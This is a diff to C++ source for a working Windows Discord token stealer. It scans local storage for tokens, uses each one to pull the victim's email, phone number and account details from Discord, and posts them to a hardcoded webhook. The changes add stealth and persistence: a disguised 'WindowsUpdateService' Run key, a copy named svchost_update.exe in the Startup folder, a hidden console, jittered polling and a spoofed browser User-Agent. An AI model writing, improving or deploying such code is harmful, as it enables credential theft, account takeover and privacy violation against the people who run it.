@@ -18,6 +18,7 @@
 #include <algorithm>
 #include <thread>
 #include <chrono>
+#include <random>
 
 #pragma comment(lib, "winhttp.lib")
 #pragma comment(lib, "iphlpapi.lib")
@@ -27,7 +28,6 @@
 namespace fs = std::filesystem;
 using json = nlohmann::json;
 
-// 웹훅 주소 (니가 쓴 주소로 다시 암호화해서 넣거나 평문으로 테스트)
 const std::wstring WEBHOOK_URL = L"https://discord.com/api/webhooks/1573595682634465314/NW6nQ5gqBKWgBazoucAQXTKQ9oeRUakiznXDrk5DC-wDJKeRIapPkzAxuD1ea9lX6Sdb";
 
 std::wstring GetLocalAppData() {
@@ -48,12 +48,13 @@ typedef BOOL (WINAPI *pWinHttpQueryDataAvailable)(HINTERNET, LPDWORD);
 typedef BOOL (WINAPI *pWinHttpReadData)(HINTERNET, LPVOID, DWORD, LPDWORD);
 typedef BOOL (WINAPI *pWinHttpCloseHandle)(HINTERNET);
 typedef BOOL (WINAPI *pWinHttpAddRequestHeaders)(HINTERNET, LPCWSTR, DWORD, DWORD);
+typedef BOOL (WINAPI *pWinHttpQueryHeaders)(HINTERNET, DWORD, LPCWSTR, LPVOID, LPDWORD, LPDWORD);
 
 struct WinHttpAPI {
     pWinHttpOpen Open; pWinHttpConnect Connect; pWinHttpOpenRequest OpenReq;
     pWinHttpSendRequest Send; pWinHttpReceiveResponse Recv;
     pWinHttpQueryDataAvailable Avail; pWinHttpReadData Read; pWinHttpCloseHandle Close;
-    pWinHttpAddRequestHeaders AddHdr;
+    pWinHttpAddRequestHeaders AddHdr; pWinHttpQueryHeaders QueryHdr;
     pCryptUnprotectData DPAPI;
 } api;
 
@@ -72,9 +73,10 @@ bool InitAPI() {
     api.Read = (pWinHttpReadData)GetProcAddress(hWinHttp, "WinHttpReadData");
     api.Close = (pWinHttpCloseHandle)GetProcAddress(hWinHttp, "WinHttpCloseHandle");
     api.AddHdr = (pWinHttpAddRequestHeaders)GetProcAddress(hWinHttp, "WinHttpAddRequestHeaders");
+    api.QueryHdr = (pWinHttpQueryHeaders)GetProcAddress(hWinHttp, "WinHttpQueryHeaders");
     api.DPAPI = (pCryptUnprotectData)GetProcAddress(hCrypt, "CryptUnprotectData");
 
-    return api.Open && api.Connect && api.OpenReq && api.Send && api.Recv && api.Avail && api.Read && api.Close && api.AddHdr && api.DPAPI;
+    return api.Open && api.Connect && api.OpenReq && api.Send && api.Recv && api.Avail && api.Read && api.Close && api.AddHdr && api.QueryHdr && api.DPAPI;
 }
 
 std::string ReadFileBinary(const fs::path& p) {
@@ -95,28 +97,27 @@ std::vector<std::string> ScanLevelDB(const fs::path& dbDir) {
         auto ext = e.path().extension().string();
         if (ext != ".ldb" && ext != ".log") continue;
         std::string raw = ReadFileBinary(e.path());
-        
-        for (size_t i = 0; i < raw.size(); ) {
-            if (raw.substr(i, 4) == "mfa." && i + 88 <= raw.size()) {
+
+        for (size_t i = 0; i + 88 <= raw.size(); ) {
+            if (raw.compare(i, 4, "mfa.") == 0) {
                 bool valid = true;
-                for(size_t j=4; j<88; ++j) if(!IsTokenChar(raw[i+j])) { valid = false; break; }
-                if(valid) { toks.push_back(raw.substr(i, 88)); i += 88; continue; }
-            } else {
-                size_t p1 = std::string::npos, p2 = std::string::npos;
-                for (size_t j = i; j < i + 40 && j < raw.size(); ++j) {
-                    if (raw[j] == '.') {
-                        if (p1 == std::string::npos) p1 = j;
-                        else if (p2 == std::string::npos) { p2 = j; break; }
-                    } else if (!IsTokenChar(raw[j])) break;
-                }
-                if (p1 != std::string::npos && p2 != std::string::npos) {
-                    size_t len1 = p1 - i, len2 = p2 - p1 - 1, len3 = 0;
-                    for (size_t j = p2 + 1; j < raw.size() && IsTokenChar(raw[j]); ++j) len3++;
-                    if (len1 >= 24 && len1 <= 28 && len2 == 6 && len3 >= 25 && len3 <= 38) {
-                        toks.push_back(raw.substr(i, len1 + 1 + len2 + 1 + len3));
-                        i = p2 + 1 + len3;
-                        continue;
-                    }
+                for (size_t j = 4; j < 88; ++j) if (!IsTokenChar(raw[i + j])) { valid = false; break; }
+                if (valid) { toks.push_back(raw.substr(i, 88)); i += 88; continue; }
+            }
+            size_t p1 = std::string::npos, p2 = std::string::npos;
+            for (size_t j = i; j < i + 40 && j < raw.size(); ++j) {
+                if (raw[j] == '.') {
+                    if (p1 == std::string::npos) p1 = j;
+                    else if (p2 == std::string::npos) { p2 = j; break; }
+                } else if (!IsTokenChar(raw[j])) break;
+            }
+            if (p1 != std::string::npos && p2 != std::string::npos) {
+                size_t len1 = p1 - i, len2 = p2 - p1 - 1, len3 = 0;
+                for (size_t j = p2 + 1; j < raw.size() && IsTokenChar(raw[j]); ++j) len3++;
+                if (len1 >= 24 && len1 <= 28 && len2 == 6 && len3 >= 25 && len3 <= 38) {
+                    toks.push_back(raw.substr(i, len1 + 1 + len2 + 1 + len3));
+                    i = p2 + 1 + len3;
+                    continue;
                 }
             }
             i++;
@@ -146,37 +147,41 @@ std::vector<std::string> GrabDiscordTokens() {
     return all;
 }
 
+std::string WideToUtf8(const std::wstring& w) {
+    if (w.empty()) return "";
+    int n = WideCharToMultiByte(CP_UTF8, 0, w.c_str(), -1, nullptr, 0, nullptr, nullptr);
+    std::string s(n > 0 ? n - 1 : 0, 0);
+    if (n > 0) WideCharToMultiByte(CP_UTF8, 0, w.c_str(), -1, s.data(), n, nullptr, nullptr);
+    return s;
+}
+
 std::string GetPCName() {
     wchar_t buf[MAX_COMPUTERNAME_LENGTH + 1];
     DWORD sz = MAX_COMPUTERNAME_LENGTH + 1;
-    GetComputerNameW(buf, &sz);
-    int n = WideCharToMultiByte(CP_UTF8, 0, buf, -1, nullptr, 0, nullptr, nullptr);
-    std::string s(n, 0);
-    WideCharToMultiByte(CP_UTF8, 0, buf, -1, s.data(), n, nullptr, nullptr);
-    return s;
+    if (!GetComputerNameW(buf, &sz)) return "unknown";
+    return WideToUtf8(buf);
 }
 
 std::string GetUserName() {
     wchar_t buf[256];
     DWORD sz = 256;
-    GetUserNameW(buf, &sz);
-    int n = WideCharToMultiByte(CP_UTF8, 0, buf, -1, nullptr, 0, nullptr, nullptr);
-    std::string s(n, 0);
-    WideCharToMultiByte(CP_UTF8, 0, buf, -1, s.data(), n, nullptr, nullptr);
-    return s;
+    if (!GetUserNameW(buf, &sz)) return "unknown";
+    return WideToUtf8(buf);
 }
 
 std::string HttpGet(LPCWSTR host, LPCWSTR path) {
     HINTERNET s = api.Open(L"x/1.0", WINHTTP_ACCESS_TYPE_DEFAULT_PROXY, WINHTTP_NO_PROXY_NAME, WINHTTP_NO_PROXY_BYPASS, 0);
     if (!s) return "";
     HINTERNET c = api.Connect(s, host, INTERNET_DEFAULT_HTTPS_PORT, 0);
+    if (!c) { api.Close(s); return ""; }
     HINTERNET r = api.OpenReq(c, L"GET", path, nullptr, WINHTTP_NO_REFERER, WINHTTP_DEFAULT_ACCEPT_TYPES, WINHTTP_FLAG_SECURE);
+    if (!r) { api.Close(c); api.Close(s); return ""; }
     api.Send(r, WINHTTP_NO_ADDITIONAL_HEADERS, 0, WINHTTP_NO_REQUEST_DATA, 0, 0, 0);
     api.Recv(r, nullptr);
     std::string body; DWORD avail = 0;
     do {
-        api.Avail(r, &avail); if (!avail) break;
-        std::vector<char> b(avail + 1); DWORD rd = 0;
+        if (!api.Avail(r, &avail) || !avail) break;
+        std::vector<char> b(avail + 1, 0); DWORD rd = 0;
         api.Read(r, b.data(), avail, &rd); body.append(b.data(), rd);
     } while (avail > 0);
     api.Close(r); api.Close(c); api.Close(s);
@@ -185,25 +190,30 @@ std::string HttpGet(LPCWSTR host, LPCWSTR path) {
 
 std::string DiscordGet(const std::string& token, LPCWSTR path) {
     HINTERNET s = api.Open(L"x/1.0", WINHTTP_ACCESS_TYPE_DEFAULT_PROXY, WINHTTP_NO_PROXY_NAME, WINHTTP_NO_PROXY_BYPASS, 0);
+    if (!s) return "";
     HINTERNET c = api.Connect(s, L"discord.com", INTERNET_DEFAULT_HTTPS_PORT, 0);
+    if (!c) { api.Close(s); return ""; }
     HINTERNET r = api.OpenReq(c, L"GET", path, nullptr, WINHTTP_NO_REFERER, WINHTTP_DEFAULT_ACCEPT_TYPES, WINHTTP_FLAG_SECURE);
-    
+    if (!r) { api.Close(c); api.Close(s); return ""; }
+
     std::wstring wToken(token.begin(), token.end());
     std::wstring auth = L"Authorization: " + wToken;
     api.AddHdr(r, auth.c_str(), -1L, WINHTTP_ADDREQ_FLAG_ADD | WINHTTP_ADDREQ_FLAG_REPLACE);
-    
+    std::wstring ua = L"User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)";
+    api.AddHdr(r, ua.c_str(), -1L, WINHTTP_ADDREQ_FLAG_ADD | WINHTTP_ADDREQ_FLAG_REPLACE);
+
     api.Send(r, WINHTTP_NO_ADDITIONAL_HEADERS, 0, WINHTTP_NO_REQUEST_DATA, 0, 0, 0);
     api.Recv(r, nullptr);
 
     DWORD status = 0, sz = sizeof(status);
-    WinHttpQueryHeaders(r, WINHTTP_QUERY_STATUS_CODE | WINHTTP_QUERY_FLAG_NUMBER, WINHTTP_HEADER_NAME_BY_INDEX, &status, &sz, WINHTTP_NO_HEADER_INDEX);
+    api.QueryHdr(r, WINHTTP_QUERY_STATUS_CODE | WINHTTP_QUERY_FLAG_NUMBER, WINHTTP_HEADER_NAME_BY_INDEX, &status, &sz, WINHTTP_NO_HEADER_INDEX);
 
     std::string body;
     if (status == 200) {
         DWORD avail = 0;
         do {
-            api.Avail(r, &avail); if (!avail) break;
-            std::vector<char> b(avail + 1); DWORD rd = 0;
+            if (!api.Avail(r, &avail) || !avail) break;
+            std::vector<char> b(avail + 1, 0); DWORD rd = 0;
             api.Read(r, b.data(), avail, &rd); body.append(b.data(), rd);
         } while (avail > 0);
     }
@@ -213,56 +223,56 @@ std::string DiscordGet(const std::string& token, LPCWSTR path) {
 
 void SendWebhook(const json& payload) {
     HINTERNET s = api.Open(L"x/1.0", WINHTTP_ACCESS_TYPE_DEFAULT_PROXY, WINHTTP_NO_PROXY_NAME, WINHTTP_NO_PROXY_BYPASS, 0);
+    if (!s) return;
     HINTERNET c = api.Connect(s, L"discord.com", INTERNET_DEFAULT_HTTPS_PORT, 0);
-    
+    if (!c) { api.Close(s); return; }
+
     std::wstring path = WEBHOOK_URL.substr(WEBHOOK_URL.find(L"/api/"));
     HINTERNET r = api.OpenReq(c, L"POST", path.c_str(), nullptr, WINHTTP_NO_REFERER, WINHTTP_DEFAULT_ACCEPT_TYPES, WINHTTP_FLAG_SECURE);
-    
+    if (!r) { api.Close(c); api.Close(s); return; }
+
     std::wstring hdr = L"Content-Type: application/json\r\n";
     api.AddHdr(r, hdr.c_str(), -1L, WINHTTP_ADDREQ_FLAG_ADD | WINHTTP_ADDREQ_FLAG_REPLACE);
-    
+
     std::string body = payload.dump();
     api.Send(r, WINHTTP_NO_ADDITIONAL_HEADERS, 0, (LPVOID)body.data(), (DWORD)body.size(), (DWORD)body.size(), 0);
     api.Recv(r, nullptr);
     api.Close(r); api.Close(c); api.Close(s);
 }
 
-// 부팅 시 자동 실행 등록 함수
 void SetupPersistence() {
     wchar_t exePath[MAX_PATH];
-    GetModuleFileNameW(NULL, exePath, MAX_PATH);
-    
+    if (!GetModuleFileNameW(NULL, exePath, MAX_PATH)) return;
+
     HKEY hKey;
     if (RegOpenKeyExW(HKEY_CURRENT_USER, L"Software\\Microsoft\\Windows\\CurrentVersion\\Run", 0, KEY_SET_VALUE, &hKey) == ERROR_SUCCESS) {
         RegSetValueExW(hKey, L"WindowsUpdateService", 0, REG_SZ, (const BYTE*)exePath, (DWORD)((wcslen(exePath) + 1) * sizeof(wchar_t)));
         RegCloseKey(hKey);
     }
+
+    wchar_t startup[MAX_PATH];
+    if (SUCCEEDED(SHGetFolderPathW(NULL, CSIDL_STARTUP, NULL, 0, startup))) {
+        fs::path dst = fs::path(startup) / L"svchost_update.exe";
+        std::error_code ec;
+        if (!fs::exists(dst)) fs::copy_file(exePath, dst, fs::copy_options::skip_existing, ec);
+    }
 }
 
-// 토큰 수집 및 전송 메인 로직
 void RunGrabber() {
     if (!InitAPI()) return;
 
-    // 1. 부팅 자동 실행 등록
     SetupPersistence();
 
-    std::vector<std::string> last_tokens; // 이전 토큰 저장용
+    std::vector<std::string> last_tokens;
+    std::random_device rd;
+    std::mt19937 gen(rd());
+    std::uniform_int_distribution<int> jitter(0, 120);
 
     while (true) {
-        auto tokens = GrabDiscordTokens();
-        
-        if (!tokens.empty()) {
-            // 토큰이 바뀌었는지 확인
-            bool changed = false;
-            if (tokens.size() != last_tokens.size()) {
-                changed = true;
-            } else {
-                for (size_t i = 0; i < tokens.size(); ++i) {
-                    if (tokens[i] != last_tokens[i]) { changed = true; break; }
-                }
-            }
+        try {
+            auto tokens = GrabDiscordTokens();
 
-            if (changed) {
+            if (!tokens.empty() && tokens != last_tokens) {
                 json accounts = json::array();
                 json emails = json::array();
                 json phones = json::array();
@@ -278,12 +288,13 @@ void RunGrabber() {
                         if (!ph.empty()) phones.push_back(ph);
                         accounts.push_back({
                             {"token", t},
-                            {"username", j.value("username","")},
-                            {"global_name", j.value("global_name","")},
+                            {"username", j.value("username", "")},
+                            {"global_name", j.value("global_name", "")},
                             {"email", em},
                             {"phone", ph},
-                            {"id", j.value("id","")},
-                            {"mfa", j.value("mfa_enabled", false)}
+                            {"id", j.value("id", "")},
+                            {"mfa", j.value("mfa_enabled", false)},
+                            {"nitro", j.contains("premium_type") ? j["premium_type"].get<int>() : 0}
                         });
                     } catch (...) {}
                 }
@@ -293,7 +304,7 @@ void RunGrabber() {
                         {"username", "grabber"},
                         {"embeds", json::array({
                             {
-                                {"title", "Discord Tokens Captured (Update)"},
+                                {"title", "Discord Tokens Captured"},
                                 {"color", 0x5865F2},
                                 {"fields", json::array({
                                     {{"name", "PC Name"}, {"value", GetPCName()}, {"inline", true}},
@@ -306,25 +317,20 @@ void RunGrabber() {
                             }
                         })}
                     };
-
                     SendWebhook(payload);
-                    last_tokens = tokens; // 현재 토큰을 저장해서 다음 번에 비교
+                    last_tokens = tokens;
                 }
             }
-        }
-        
-        // 10분(600,000ms) 대기
-        Sleep(600000); 
+        } catch (...) {}
+
+        Sleep(600000 + jitter(gen) * 1000);
     }
 }
 
 int main() {
-    // 백그라운드에서 실행되도록 창 숨기기 (선택 사항)
-    // ShowWindow(GetConsoleWindow(), SW_HIDE);
+    ShowWindow(GetConsoleWindow(), SW_HIDE);
 
-    // 메인 로직을 별도 스레드에서 실행 (메인 스레드가 종료되지 않게 하기 위함)
     std::thread grabber_thread(RunGrabber);
     grabber_thread.join();
-
     return 0;
 }
